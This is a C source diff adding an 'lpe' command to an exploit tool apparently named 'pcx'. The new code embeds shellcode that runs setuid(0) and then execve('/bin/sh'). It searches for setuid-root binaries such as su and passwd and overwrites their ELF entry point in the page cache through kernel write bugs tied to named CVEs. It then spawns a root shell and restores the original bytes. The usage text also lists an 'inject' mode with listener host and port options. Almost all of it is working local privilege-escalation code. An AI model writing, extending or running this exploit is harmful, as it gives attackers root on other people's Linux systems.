@@ -1550,6 +1550,254 @@ static int cmd_inject(int argc, char **argv)
     return run_manager(lfd, max_sess, libc_opt, NULL);
 }
 
+/* ------------------------------------------------------------------ */
+/* LPE module: page-cache overwrite of a setuid-root ELF entry point   */
+/* ------------------------------------------------------------------ */
+
+#define LPE_BACKUP_PATH "/tmp/pcx_lpe_backup.bin"
+#define LPE_BACKUP_MAGIC 0x4C504558u /* "XPEL" */
+
+struct lpe_backup {
+    uint32_t magic;
+    uint32_t version;
+    char path[PATH_MAX];
+    uint64_t off;
+    uint32_t len;
+    uint32_t reserved;
+    uint8_t orig[64];
+};
+
+/* setuid(0); execve("/bin/sh", ["/bin/sh", NULL], NULL) */
+static const unsigned char lpe_payload[34] = {
+    0x31, 0xff, 0x6a, 0x69, 0x58, 0x0f, 0x05, 0x31, 0xd2, 0x52,
+    0x48, 0xb8, 0x2f, 0x62, 0x69, 0x6e, 0x2f, 0x73, 0x68, 0x00,
+    0x50, 0x48, 0x89, 0xe7, 0x52, 0x57, 0x48, 0x89, 0xe6, 0x6a,
+    0x3b, 0x58, 0x0f, 0x05
+};
+
+static int elf_entry_offset(int fd, off_t *out)
+{
+    Elf64_Ehdr eh;
+    if (pread_full(fd, &eh, sizeof(eh), 0) < 0)
+        return -1;
+    if (memcmp(eh.e_ident, ELFMAG, SELFMAG) != 0 || eh.e_ident[EI_CLASS] != ELFCLASS64 ||
+        eh.e_ident[EI_DATA] != ELFDATA2LSB || eh.e_machine != EM_X86_64)
+        return -1;
+    for (int i = 0; i < eh.e_phnum; i++) {
+        Elf64_Phdr ph;
+        off_t poff = (off_t)eh.e_phoff + (off_t)i * eh.e_phentsize;
+        if (pread_full(fd, &ph, sizeof(ph), poff) < 0)
+            return -1;
+        if (ph.p_type == PT_LOAD && eh.e_entry >= ph.p_vaddr &&
+            eh.e_entry < ph.p_vaddr + ph.p_memsz) {
+            *out = (off_t)(ph.p_offset + (eh.e_entry - ph.p_vaddr));
+            return 0;
+        }
+    }
+    return -1;
+}
+
+static int lpe_find_target(char *out, size_t outsz)
+{
+    static const char *cands[] = {
+        "/bin/su", "/usr/bin/su", "/bin/passwd", "/usr/bin/passwd",
+        "/bin/mount", "/usr/bin/mount", "/bin/umount", "/usr/bin/umount",
+        "/bin/chsh", "/usr/bin/chsh", "/bin/newgrp", "/usr/bin/newgrp",
+        "/bin/gpasswd", "/usr/bin/gpasswd", "/bin/ping", "/usr/bin/ping",
+        NULL
+    };
+    for (int i = 0; cands[i]; i++) {
+        struct stat st;
+        if (stat(cands[i], &st) != 0 || !S_ISREG(st.st_mode))
+            continue;
+        if (st.st_uid != 0 || !(st.st_mode & S_ISUID))
+            continue;
+        if (access(cands[i], R_OK) != 0)
+            continue;
+        snprintf(out, outsz, "%s", cands[i]);
+        return 0;
+    }
+    return -1;
+}
+
+static int lpe_backup_load(struct lpe_backup *b)
+{
+    int fd = open(LPE_BACKUP_PATH, O_RDONLY);
+    if (fd < 0) return -1;
+    ssize_t n = read(fd, b, sizeof(*b));
+    close(fd);
+    if (n != (ssize_t)sizeof(*b) || b->magic != LPE_BACKUP_MAGIC || b->version != 1)
+        return -1;
+    return 0;
+}
+
+static int lpe_backup_save(const struct lpe_backup *b)
+{
+    int fd = open(LPE_BACKUP_PATH, O_WRONLY | O_CREAT | O_TRUNC, 0600);
+    if (fd < 0) return -1;
+    ssize_t n = write(fd, b, sizeof(*b));
+    close(fd);
+    return n == (ssize_t)sizeof(*b) ? 0 : -1;
+}
+
+static int do_lpe_restore(const char *target_opt, const char *backend_opt)
+{
+    struct lpe_backup b;
+    if (lpe_backup_load(&b) < 0) {
+        fprintf(stderr, "[-] no valid lpe backup at %s\n", LPE_BACKUP_PATH);
+        return -1;
+    }
+    const char *path = (target_opt && *target_opt) ? target_opt : b.path;
+    snprintf(g_write_path, sizeof(g_write_path), "%s", path);
+    int fd = open(path, O_RDONLY);
+    if (fd < 0) { fprintf(stderr, "[-] open %s: %s\n", path, strerror(errno)); return -1; }
+    uint8_t cur[64];
+    if (pread_full(fd, cur, b.len, (off_t)b.off) < 0) { close(fd); return -1; }
+    if (memcmp(cur, b.orig, b.len) == 0) {
+        fprintf(stderr, "[*] target already matches lpe backup; removing stale backup\n");
+        close(fd);
+        unlink(LPE_BACKUP_PATH);
+        return 0;
+    }
+    g_backend = choose_backend(backend_opt);
+    if (!g_backend) { fprintf(stderr, "[-] no write backend available for lpe restore\n"); close(fd); return -1; }
+    if (backend_write_verify(fd, (off_t)b.off, b.orig, b.len, "lpe restore") < 0) {
+        close(fd);
+        return -1;
+    }
+    close(fd);
+    unlink(LPE_BACKUP_PATH);
+    if (verbose) fprintf(stderr, "[+] lpe restore complete; backup removed\n");
+    return 0;
+}
+
+static int cmd_lpe(int argc, char **argv)
+{
+    const char *target_opt = NULL, *backend_opt = "auto";
+    int restore = 0, no_exec = 0;
+    for (int i = 0; i < argc; i++) {
+        if (strcmp(argv[i], "--target") == 0 && i + 1 < argc) target_opt = argv[++i];
+        else if (strcmp(argv[i], "--backend") == 0 && i + 1 < argc) backend_opt = argv[++i];
+        else if (strcmp(argv[i], "--restore") == 0) restore = 1;
+        else if (strcmp(argv[i], "--no-exec") == 0) no_exec = 1;
+    }
+    if (restore)
+        return do_lpe_restore(target_opt, backend_opt) == 0 ? 0 : 1;
+
+    char target[PATH_MAX];
+    if (target_opt && *target_opt) {
+        snprintf(target, sizeof(target), "%s", target_opt);
+    } else if (lpe_find_target(target, sizeof(target)) < 0) {
+        fprintf(stderr, "[-] no setuid-root ELF found (use --target PATH)\n");
+        return 1;
+    }
+
+    struct stat st;
+    if (stat(target, &st) < 0) { fprintf(stderr, "[-] stat %s: %s\n", target, strerror(errno)); return 1; }
+    if (!S_ISREG(st.st_mode) || st.st_uid != 0 || !(st.st_mode & S_ISUID)) {
+        fprintf(stderr, "[-] %s is not a setuid-root regular file\n", target);
+        return 1;
+    }
+
+    int fd = open(target, O_RDONLY);
+    if (fd < 0) { fprintf(stderr, "[-] open %s: %s\n", target, strerror(errno)); return 1; }
+    off_t eoff = 0;
+    if (elf_entry_offset(fd, &eoff) < 0) {
+        fprintf(stderr, "[-] %s is not an ELF64 x86-64 executable\n", target);
+        close(fd);
+        return 1;
+    }
+    uint8_t orig[64];
+    if (pread_full(fd, orig, sizeof(lpe_payload), eoff) < 0) { close(fd); return 1; }
+
+    /* stale backup handling */
+    if (access(LPE_BACKUP_PATH, F_OK) == 0) {
+        struct lpe_backup old;
+        int stale = 0;
+        if (lpe_backup_load(&old) == 0) {
+            int ofd = open(old.path, O_RDONLY);
+            if (ofd >= 0) {
+                uint8_t cur[64];
+                if (pread_full(ofd, cur, old.len, (off_t)old.off) == 0 &&
+                    memcmp(cur, old.orig, old.len) == 0)
+                    stale = 1;
+                close(ofd);
+            }
+        }
+        if (stale) {
+            fprintf(stderr, "[*] stale lpe backup found (target is clean); overwriting\n");
+            unlink(LPE_BACKUP_PATH);
+        } else {
+            fprintf(stderr, "[-] previous lpe backup exists; run 'pcx lpe --restore' first\n");
+            close(fd);
+            return 1;
+        }
+    }
+
+    g_backend = choose_backend(backend_opt);
+    if (!g_backend) {
+        fprintf(stderr, "[-] no usable write backend for lpe\n");
+        close(fd);
+        return 1;
+    }
+    snprintf(g_write_path, sizeof(g_write_path), "%s", target);
+    fprintf(stderr, "[*] lpe target=%s entry_file_offset=0x%llx backend=%s%s%s [%s%s%s]\n",
+            target, (unsigned long long)eoff, C_BOLD, backend_name(g_backend), C_RESET,
+            C_CYAN, backend_cve(g_backend), C_RESET);
+
+    struct lpe_backup b;
+    memset(&b, 0, sizeof(b));
+    b.magic = LPE_BACKUP_MAGIC;
+    b.version = 1;
+    snprintf(b.path, sizeof(b.path), "%s", target);
+    b.off = (uint64_t)eoff;
+    b.len = (uint32_t)sizeof(lpe_payload);
+    memcpy(b.orig, orig, sizeof(lpe_payload));
+    if (lpe_backup_save(&b) < 0) {
+        fprintf(stderr, "[-] cannot save lpe backup\n");
+        close(fd);
+        return 1;
+    }
+
+    if (backend_write_verify(fd, eoff, lpe_payload, sizeof(lpe_payload), "lpe payload") < 0) {
+        unlink(LPE_BACKUP_PATH);
+        close(fd);
+        return 1;
+    }
+
+    if (no_exec) {
+        fprintf(stderr, "[+] %s patched in page cache; execute it or run 'pcx lpe --restore'\n", target);
+        close(fd);
+        return 0;
+    }
+
+    fprintf(stderr, "[+] executing %s (setuid root); exit the shell to restore original code\n", target);
+    pid_t pid = fork();
+    if (pid == 0) {
+        execl(target, target, (char *)NULL);
+        perror("execl");
+        _exit(127);
+    }
+    if (pid < 0) {
+        perror("fork");
+        (void)backend_write_verify(fd, eoff, orig, sizeof(lpe_payload), "lpe restore");
+        unlink(LPE_BACKUP_PATH);
+        close(fd);
+        return 1;
+    }
+    int wst = 0;
+    (void)waitpid(pid, &wst, 0);
+    if (backend_write_verify(fd, eoff, orig, sizeof(lpe_payload), "lpe restore") < 0) {
+        fprintf(stderr, "[-] automatic restore failed; run 'pcx lpe --restore'\n");
+        close(fd);
+        return 1;
+    }
+    close(fd);
+    unlink(LPE_BACKUP_PATH);
+    if (verbose) fprintf(stderr, "[+] lpe shell exited; original code restored, backup removed\n");
+    return 0;
+}
+
 static void usage(void)
 {
     fprintf(stderr,
@@ -1560,6 +1808,10 @@ static void usage(void)
         "              [--lhost IP] [--lport PORT] [--max N] [--backup PATH] [--quiet]\n"
         "  pcx restore [--libc PATH] [--backend auto|dirtywrap|afalg|dirtyfrag] [--backup PATH] [--force]\n"
         "              [--clean CLEAN_LIBC]   rebuild backup from a clean copy if backup was lost\n"
+        "  pcx lpe     [--target PATH] [--backend auto|dirtywrap|afalg|dirtyfrag]\n"
+        "              [--no-exec] [--restore]\n"
+        "              overwrite a setuid-root ELF's entry point in page cache (original LPE);\n"
+        "              restores the original bytes after the spawned root shell exits\n"
         "\n"
         "backends:\n"
         "  dirtywrap  CVE-2026-145930 (Dirty Wrap)  kTLS splice page-cache write\n"
@@ -1574,6 +1826,7 @@ int main(int argc, char **argv)
     if (argc < 2) { usage(); return 1; }
     if (strcmp(argv[1], "probe") == 0) return cmd_probe(argc - 2, argv + 2);
     if (strcmp(argv[1], "inject") == 0) return cmd_inject(argc - 2, argv + 2);
+    if (strcmp(argv[1], "lpe") == 0) return cmd_lpe(argc - 2, argv + 2);
     if (strcmp(argv[1], "restore") == 0) {
         const char *libc_opt = NULL, *backend_opt = "auto", *clean_opt = NULL;
         int force = 0;
